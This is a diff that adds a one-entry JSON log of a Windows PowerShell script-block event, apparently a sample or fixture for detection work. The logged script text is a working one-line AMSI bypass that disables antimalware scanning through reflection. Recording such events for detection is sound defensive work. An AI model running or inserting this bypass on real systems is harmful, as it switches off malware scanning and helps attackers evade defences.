@@ -1,0 +1,7 @@
+[
+  {
+    "EventID": 4104,
+    "Computer": "LR-WS01.lotus.internal",
+    "ScriptBlockText": "[Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)"
+  }
+]
